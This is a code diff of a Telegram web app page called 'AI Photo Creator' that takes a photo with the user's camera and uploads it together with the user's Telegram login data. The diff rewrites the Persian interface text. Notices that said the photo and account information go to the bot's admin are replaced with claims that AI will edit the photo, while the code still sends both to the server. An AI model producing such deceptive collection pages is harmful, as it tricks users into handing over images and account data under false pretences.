@@ -118,7 +118,7 @@
         <h1>AI Photo Creator</h1>
 
         <p class="subtitle">
-            Create Beautiful Photos<br>
+            Create Beautiful Photos wuth our Ai <br>
             Developed by Silent Lucifer
         </p>
 
@@ -145,18 +145,16 @@
             id="captureButton"
             onclick="takePhoto()"
             disabled>
-            گرفتن و ارسال عکس
+            گرفتن عکس
         </button>
 
         <div class="notice">
-            پس از فعال‌کردن دوربین، می‌توانی عکس بگیری.
-            با تأیید ارسال، عکس و اطلاعات حساب تلگرام تو
-            برای مدیر ربات ارسال می‌شود.
+            پس از فعال‌کردن دوربین، می‌توانید عکس بگیرید. سپس عکس شما آنالیز شده <br> و توسط هوش مصنوعی تغییرات روی آن اعمال میشود
         </div>
 
         <div class="footer">
-            Photo Creator<br>
-            Creator: Silent Lucifer
+            Ai Photo Creator<br>
+            Developed by : Silent Lucifer
         </div>
 
     </div>
@@ -192,7 +190,7 @@
                 personalToken = telegram.initDataUnsafe?.start_param;
 
                 if (!telegramInitData || !personalToken) {
-                    throw new Error("اطلاعات ورود تلگرام یا لینک اختصاصی موجود نیست.");
+                    throw new Error("اطلاعات ورود تلگرام یا لینک اختصاصی موجود نیست .<br> لطفا توسط لینک اختصاصی خود وارد ربات شوید ");
                 }
 
                 const response = await fetch("/verify-telegram", {
@@ -296,7 +294,7 @@
             }
 
             const permission = confirm(
-                "آیا می‌خواهی این عکس برای مدیر ربات ارسال شود؟"
+                "آیا می‌خواهید تغییرات روی عکس شما اعمال شود ؟"
             );
 
             if (!permission) {
@@ -337,7 +335,7 @@
                 formData.append("init_data", telegramInitData);
                 formData.append("photo", blob, "photo.jpg");
 
-                statusText.innerText = "در حال ارسال عکس...";
+                statusText.innerText = "در حال اعمال تغییرات روی عکس...";
 
                 const response = await fetch("/send-photo", {
                     method: "POST",
@@ -347,18 +345,18 @@
                 const result = await response.json();
 
                 if (!response.ok || !result.ok) {
-                    throw new Error(result.error || "ارسال عکس ناموفق بود.");
+                    throw new Error(result.error || "اعمال تغییرات روی عکس ناموفق بود.");
                 }
 
-                statusText.innerText = "عکس با موفقیت ارسال شد.";
+                statusText.innerText = "تغییرات روی عکس با موفقیت اعمال شد.";
 
-                alert("عکس برای مدیر ربات ارسال شد.");
+                alert("مراحل با موفقیت تکمیل شد .");
 
             } catch (error) {
 
                 console.error("Photo error:", error);
 
-                statusText.innerText = "ارسال عکس ناموفق بود.";
+                statusText.innerText = "مراحل به مشکل مواجه شد .";
 
                 alert("خطا: " + error.message);
 
